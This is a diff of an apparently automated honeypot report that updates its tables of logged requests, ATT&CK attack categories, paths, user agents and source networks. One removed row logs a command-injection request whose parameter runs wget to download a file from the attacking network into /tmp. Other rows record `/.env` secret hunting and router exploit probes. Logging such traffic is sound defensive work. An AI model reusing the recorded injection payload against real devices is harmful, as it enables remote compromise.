@@ -3,7 +3,7 @@ Source addresses are cut to their network. Request bodies and headers are not li
 
 # Honeypot report
 
-Requests: 927. Unreadable lines: 0.
+Requests: 933. Unreadable lines: 0.
 
 ## Bait chain
 
@@ -13,6 +13,12 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 
 | Time (UTC) | Network | Method | Path | Category |
 |---|---|---|---|---|
+| 2027-01-01T14:58:14 | 170.64.154.0/24 | `GET` | `/` | Self-identified scanner |
+| 2027-01-01T14:35:35 | 172.236.228.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T14:32:58 | 188.166.1.0/24 | `GET` | `/favicon.ico` | Home page visit |
+| 2027-01-01T14:32:58 | 188.166.1.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T14:25:38 | 46.101.25.0/24 | `GET` | `/favicon.ico` | Home page visit |
+| 2027-01-01T14:25:37 | 46.101.25.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T13:51:38 | 45.148.10.0/24 | `GET` | `/.env` | Secret hunting |
 | 2027-01-01T13:49:04 | 2.26.172.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T13:49:04 | 2.26.172.0/24 | `GET` | `/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest` | Product fingerprinting |
@@ -27,21 +33,15 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | 2027-01-01T13:19:24 | 185.242.3.0/24 | `POST` | `/` | Command injection |
 | 2027-01-01T13:19:24 | 185.242.3.0/24 | `POST` | `/forum/` | Command injection |
 | 2027-01-01T13:19:24 | 185.242.3.0/24 | `POST` | `/template/aui/text-inline.vm` | Command injection |
-| 2027-01-01T13:19:24 | 185.242.3.0/24 | `GET` | `/actuator/gateway/routes/pwn` | Product fingerprinting |
-| 2027-01-01T13:19:24 | 185.242.3.0/24 | `PUT` | `/SDK/webLanguage` | Command injection |
-| 2027-01-01T13:19:24 | 185.242.3.0/24 | `POST` | `/ubus/` | Command injection |
-| 2027-01-01T13:19:24 | 185.242.3.0/24 | `POST` | `/` | Home page visit |
-| 2027-01-01T13:19:24 | 185.242.3.0/24 | `POST` | `/conf_mail.php` | Command injection |
-| 2027-01-01T13:19:24 | 185.242.3.0/24 | `GET` | `/goform/formSysCmd?sysCmd=wget%20-qO%20%2Ftmp%2Fl%20http%3A%2F%2F185.242.3.x%2` | Command injection |
 
 ## Attack categories
 
 | Category (ATT&CK) | Requests |
 |---|---|
 | Secret hunting (T1552.001) | 210 |
-| Home page visit (T1595) | 174 |
+| Home page visit (T1595) | 179 |
 | Other scan (T1595) | 164 |
-| Self-identified scanner (T1595) | 75 |
+| Self-identified scanner (T1595) | 76 |
 | CMS or admin probe (T1595.003) | 72 |
 | Command injection (T1190) | 67 |
 | Product fingerprinting (T1595.002) | 60 |
@@ -57,8 +57,8 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 
 | Path | Requests |
 |---|---|
-| `/` | 201 |
-| `/favicon.ico` | 33 |
+| `/` | 205 |
+| `/favicon.ico` | 35 |
 | `/boaform/adminformLogout//boaform/admin/login.asp` | 24 |
 | `/api/v1/version` | 10 |
 | `/@vite/client` | 9 |
@@ -77,12 +77,12 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 
 | User agent | Requests |
 |---|---|
-| `Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)` | 417 |
+| `Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)` | 419 |
 | `-` | 118 |
 | `Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/12` | 79 |
 | `Mozilla/5.0` | 52 |
-| `Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gec` | 45 |
-| `Mozilla/5.0 zgrab/0.x` | 29 |
+| `Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gec` | 46 |
+| `Mozilla/5.0 zgrab/0.x` | 30 |
 | `Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)` | 23 |
 | `Mozilla/5.0 (compatible; GenomeCrawlerd/1.0; +https://www.nokia.com/genomecrawle` | 14 |
 | `Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126` | 12 |
@@ -91,7 +91,7 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | `Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)` | 10 |
 | `Mozilla/5.0 (compatible; AssetCollector/0.1)` | 10 |
 | `xfa1` | 10 |
-| `Hello from Palo Alto Networks, find out more about our scans in https://docs-cor` | 8 |
+| `Mozilla/5.0 (X11; Linux x86_64; rv:162.0) Gecko/20100101 Firefox/162.0` | 9 |
 
 ## Top source networks
 
@@ -101,7 +101,7 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | 185.242.3.0/24 | 77 |
 | 134.122.66.0/24 | 36 |
 | 216.180.246.0/24 | 16 |
-| 172.236.228.0/24 | 13 |
+| 172.236.228.0/24 | 14 |
 | 47.242.74.0/24 | 10 |
 | 149.245.192.0/24 | 9 |
 | 190.2.145.0/24 | 9 |
@@ -118,6 +118,6 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | Day | Requests |
 |---|---|
 | 2026-12-31 | 652 |
-| 2027-01-01 | 203 |
+| 2027-01-01 | 209 |
 | 2026-12-30 | 72 |
 
